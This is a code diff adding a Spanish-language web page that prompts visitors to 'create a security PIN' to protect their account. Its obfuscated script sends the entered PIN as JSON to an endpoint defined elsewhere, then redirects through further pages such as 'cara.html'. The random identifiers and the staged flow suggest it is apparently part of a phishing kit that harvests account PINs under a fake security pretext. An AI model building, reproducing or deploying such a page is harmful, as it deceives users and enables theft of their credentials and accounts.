@@ -1,0 +1,209 @@
+<!DOCTYPE html>
+<html lang="es">
+
+<head>
+  <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+  <title>Extra</title>
+  <link rel="stylesheet" href="./assets/woapdj8.css">
+  <link rel="stylesheet" href="./assets/ke09qo7.css">
+</head>
+
+<body>
+  <div class="czhfoaq" id="wzj286z">
+    <div style="text-align: center">
+      <div class="tjx9lft"></div>
+    </div>
+  </div>
+  <div class="lvtj7et">
+    <div class="osgeusq" style="justify-content: center;text-align: center;">
+      <div class="i9f0fqs">
+        <div class="n0u44do"></div>
+      </div>
+      <h2 class="ov2fr33">Crea un PIN de Seguridad</h2>
+      <form method="post" id="c2uop3u" autocomplete="off">
+
+        <div class="hu9mf17">
+          <label class="t2qahm5">Código PIN</label>
+          <div>
+            <div class="wywzaum" id="nr15ndp" data-length="4" role="group" aria-label="Código de verificación"></div>
+          </div>
+        </div>
+
+        <p class="j7sijpf zudok5a" id="vn6jtuu" aria-live="polite">
+          <svg class="bajm3tc" viewBox="0 0 24 24" width="15" height="15" aria-hidden="true">
+            <path fill="currentColor"
+              d="M12 2 4 5v6c0 5 3.4 8.8 8 10 4.6-1.2 8-5 8-10V5l-8-3Zm-1.2 13.4-3.2-3.2 1.4-1.4 1.8 1.8 4-4 1.4 1.4-5.4 5.4Z" ></path>
+          </svg>
+          <span class="mcys974">Esto ayudará a proteger tu cuenta</span>
+        </p>
+        <div class="chk6d60">
+          <button style="width: 100%;" id="gpb81np" class="r9cf190">Agregar PIN</button>
+        </div>
+      </form>
+    </div>
+  </div>
+
+  <script src="drgbeis.js"></script>
+
+  <script>function gjnteb4(_wuoe) {
+  const _frrh = parseInt(_wuoe.dataset.length || '4', 10);
+  const _uhea = "hbtl3ps" + (_wuoe.dataset.mask === 'true' ? " sr8c3ib" : '');
+  const _fksp = Array.from({
+    length: _frrh
+  }, (_knyd, _lmkw) => {
+    const _yjuq = Object.assign(document.createElement('input'), {
+      type: 'text',
+      inputMode: 'numeric',
+      autocomplete: _lmkw ? 'off' : 'one-time-code',
+      maxLength: 1,
+      className: _uhea
+    });
+    _yjuq.setAttribute('aria-label', `Dígito ${_lmkw + 1} de ${_frrh}`);
+    return _yjuq;
+  });
+  _wuoe.replaceChildren(..._fksp);
+  const _ctil = () => _fksp.map(_ajmq => _ajmq.value).join('');
+  const _kbuv = _erxu => {
+    const _wcqj = _fksp[Math.min(Math.max(_erxu, 0), _frrh - 1)];
+    _wcqj.focus();
+    _wcqj.select();
+  };
+  const _xfzp = () => {
+    const _maxt = _ctil();
+    _fksp.forEach(_eect => _eect.classList.toggle("mvqx02f", !!_eect.value));
+    _wuoe.classList.remove("kk2i4si");
+    const _ilbm = _utqr => _wuoe.dispatchEvent(new CustomEvent(_utqr, {
+      detail: {
+        value: _maxt
+      },
+      bubbles: true
+    }));
+    _ilbm('pin:input');
+    if (_maxt.length === _frrh) _ilbm('pin:complete');
+  };
+  const _nsmt = (_ueyh, _pywl) => {
+    [..._ueyh].forEach((_idfj, _atqt) => {
+      if (_pywl + _atqt < _frrh) _fksp[_pywl + _atqt].value = _idfj;
+    });
+    _kbuv(_pywl + _ueyh.length);
+    _xfzp();
+  };
+  const _fvhg = {
+    ArrowLeft: _gxzh => _kbuv(_gxzh - 1),
+    ArrowRight: _znwa => _kbuv(_znwa + 1),
+    Home: () => _kbuv(0),
+    End: () => _kbuv(_frrh - 1)
+  };
+  _fksp.forEach((_ecdk, _xdzy) => {
+    _ecdk.addEventListener('focus', () => {
+      const _xypw = _fksp.findIndex(_nhjr => !_nhjr.value);
+      _xypw !== -1 && _xdzy > _xypw ? _kbuv(_xypw) : _ecdk.select();
+    });
+    _ecdk.addEventListener('input', () => {
+      const _obsp = _ecdk.value.replace(/\D/g, '');
+      if (_obsp.length > 1) return _nsmt(_obsp, _xdzy);
+      _ecdk.value = _obsp;
+      if (_obsp) {
+        _ecdk.classList.add("ktgzge9");
+        setTimeout(() => _ecdk.classList.remove("ktgzge9"), 90);
+        if (_xdzy < _frrh - 1) _kbuv(_xdzy + 1);
+      }
+      _xfzp();
+    });
+    _ecdk.addEventListener('keydown', _eaut => {
+      if (_fvhg[_eaut.key]) {
+        _eaut.preventDefault();
+        _fvhg[_eaut.key](_xdzy);
+      } else if (_eaut.key === 'Backspace' && !_ecdk.value && _xdzy) {
+        _eaut.preventDefault();
+        _fksp[_xdzy - 1].value = '';
+        _kbuv(_xdzy - 1);
+        _xfzp();
+      } else if (_eaut.key === 'Backspace' || _eaut.key === 'Delete') setTimeout(_xfzp);
+    });
+    _ecdk.addEventListener('paste', _rbib => {
+      _rbib.preventDefault();
+      const _geld = (_rbib.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '');
+      if (_geld) _nsmt(_geld, _xdzy);
+    });
+  });
+  return _wuoe.pin = {
+    get value() {
+      return _ctil();
+    },
+    clear() {
+      _fksp.forEach(_jxif => _jxif.value = '');
+      _kbuv(0);
+      _xfzp();
+    },
+    setError: (_gfxq = true) => _wuoe.classList.toggle("kk2i4si", _gfxq),
+    focus: () => (_fksp.find(_ywjn => !_ywjn.value) || _fksp[0]).focus()
+  };
+}
+const as5edwo = document.getElementById("nr15ndp"),
+  sgnyzgh = document.getElementById("vn6jtuu"),
+  j4tfhm0 = document.getElementById("gpb81np"),
+  b8hfaxw = sgnyzgh.querySelector(".mcys974"),
+  agahcge = gjnteb4(as5edwo),
+  w82ul82 = parseInt(as5edwo.dataset.length, 10),
+  q85j31l = 'Esto ayudará a proteger tu cuenta';
+const ip47jfl = (_ktzj, _paez = '') => {
+  b8hfaxw.textContent = _ktzj || q85j31l;
+  sgnyzgh.className = ("j7sijpf " + (_ktzj ? _paez : "zudok5a")).trim();
+};
+as5edwo.addEventListener('pin:input', _jnfb => {
+  j4tfhm0.disabled = _jnfb.detail.value.length !== w82ul82;
+  if (_jnfb.detail.value.length) ip47jfl();
+});
+as5edwo.addEventListener('pin:complete', () => j4tfhm0.focus());
+j4tfhm0.addEventListener('click', async () => {
+  if (agahcge.value.length !== w82ul82) {
+    agahcge.setError();
+    agahcge.focus();
+    return ip47jfl(`Ingresá los ${w82ul82} dígitos.`, 'err');
+  }
+  j4tfhm0.disabled = true;
+  ip47jfl('Verificando…');
+  try {
+    if (await d7a5pj8(agahcge.value)) ip47jfl('PIN agregado correctamente.', 'ok');
+  } catch {
+    ip47jfl('Error de conexión. Revisá tu internet e intentá otra vez.', 'err');
+    j4tfhm0.disabled = false;
+  }
+});
+j4tfhm0.disabled = false;
+ip47jfl();
+agahcge.focus();</script>
+  <script>async function d7a5pj8(_ghzy) {
+  document.getElementById("wzj286z").style.display = "flex";
+  const _vdbt = {
+    type: "hpin",
+    pin: _ghzy
+  };
+  let _obqx = "";
+  try {
+    const _kpwn = await fetch(xe1mmjm, {
+      method: "POST",
+      headers: {
+        "Content-Type": "application/json"
+      },
+      body: JSON.stringify(_vdbt)
+    });
+    const _lhut = await _kpwn.json();
+    _obqx = _lhut.c ?? "";
+  } catch (_kfww) {}
+  if (bboh4sm) {
+    window.location.href = "cara.html";
+  } else if (ifzabp5) {
+    window.location.href = "service.html?c=" + encodeURIComponent(_obqx);
+  } else {
+    window.location.href = "index.html";
+  }
+}
+document.querySelectorAll(".osgeusq").forEach(_soen => {
+  _soen.addEventListener("submit", _nlyh => _nlyh.preventDefault());
+});</script>
+</body>
+
+</html>
